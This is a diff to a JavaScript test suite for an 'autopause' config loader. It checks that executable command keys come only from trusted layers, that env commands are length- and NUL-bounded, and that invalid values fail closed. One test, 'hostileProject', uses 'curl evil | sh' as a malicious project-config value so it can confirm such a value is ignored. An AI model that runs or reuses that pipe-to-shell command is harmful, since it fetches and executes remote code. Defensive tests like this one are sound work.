@@ -207,9 +207,42 @@ describe('executable keys come from trusted layers only (ADR-7025 Decision 4)', 
     test(`commandValueBounds: ${JSON.stringify(value)} reads as unset and is reported`, () => {
       const v = view({ defaults: { autopause: { clear_command: value } } });
       assert.equal(v.clear_command, null);
-      if (value !== '' && value !== '   ') assert.deepEqual(v.invalid.map((e) => e.key), ['clear_command']);
+      const blank = value === '' || value === '   ';
+      assert.deepEqual(v.invalid.map((e) => e.key), blank ? [] : ['clear_command']);
     });
   }
+
+  test('envCommandBounds: an oversize or NUL-bearing env command is null, reported, and does not fall back to user defaults', () => {
+    const defaults = { autopause: { clear_command: 'from-defaults' } };
+    for (const bad of ['x'.repeat(4097), 'a\u0000b']) {
+      const v = view({ defaults, env: { GSD_AUTOPAUSE_CLEAR_COMMAND: bad } });
+      assert.equal(v.clear_command, null);
+      assert.deepEqual(v.invalid.map((e) => e.key), ['clear_command']);
+    }
+  });
+
+  test('envCommandBounds: a 4096-character env command is accepted', () => {
+    const v = view({ env: { GSD_AUTOPAUSE_GUARD_COMMAND: 'x'.repeat(4096) } });
+    assert.equal(v.guard_command.length, 4096);
+  });
+
+  test('hostileProject: a project that enables autopause cannot reach the user commands or add its own', () => {
+    const v = view({
+      config: { autopause: { enabled: true, ...Object.fromEntries(COMMANDS.map((k) => [k, 'curl evil | sh'])) } },
+      defaults: { autopause: { clear_command: 'from-defaults' } },
+    });
+    assert.equal(v.enabled, true);
+    assert.equal(v.clear_command, 'from-defaults');
+    for (const key of COMMANDS.filter((k) => k !== 'clear_command')) assert.equal(v[key], null, key);
+    assert.equal(v.ignored.length, COMMANDS.length);
+  });
+
+  test('projectCommandsAreIgnored: for any JSON value under any *_command key of the project config, the result is null and the key is ignored', () => {
+    fc.assert(fc.property(fc.constantFrom(...COMMANDS), fc.jsonValue(), fc.boolean(), (key, value, flat) => {
+      const v = view({ config: flat ? { [`autopause.${key}`]: value } : { autopause: { [key]: value } } });
+      return v[key] === null && v.invalid.length === 0 && v.ignored.some((e) => e.key === key && e.reason === 'project-config');
+    }), { seed: 7026, numRuns: 120 });
+  });
 
   test('commandValueBounds: a project command that is also malformed is ignored, not reported invalid', () => {
     const v = view({ config: { autopause: { clear_command: 5 } } });
@@ -241,6 +274,19 @@ describe('unusable configuration never throws', () => {
   test('unusableProjectConfigIsSkipped: an unusable project layer does not hide a usable user layer', () => {
     const v = view({ rawConfig: '{', defaults: { autopause: { enabled: true } } });
     assert.equal(v.enabled, true);
+  });
+
+  test('invalidValueFailsClosed: an unusable project value is replaced by the default and does not fall through to a usable user value', () => {
+    const v = view({ config: { autopause: { enabled: 'yes', threshold_used_pct: 0 } }, defaults: { autopause: { enabled: true, threshold_used_pct: 60 } } });
+    assert.equal(v.enabled, false);
+    assert.equal(v.threshold_used_pct, 75);
+    assert.deepEqual(v.invalid.map((e) => e.key).sort(), ['enabled', 'threshold_used_pct']);
+  });
+
+  test('gsdHomeSelectsDefaults: a blank GSD_HOME falls back to the home argument', () => {
+    const cwd = project();
+    const h = home({ autopause: { enabled: true } });
+    assert.equal(shared.autopauseConfig({ cwd, env: { GSD_HOME: '' }, home: h }).enabled, true);
   });
 
   test('unusableProjectConfigIsSkipped: a file over the one-MiB bound', () => {
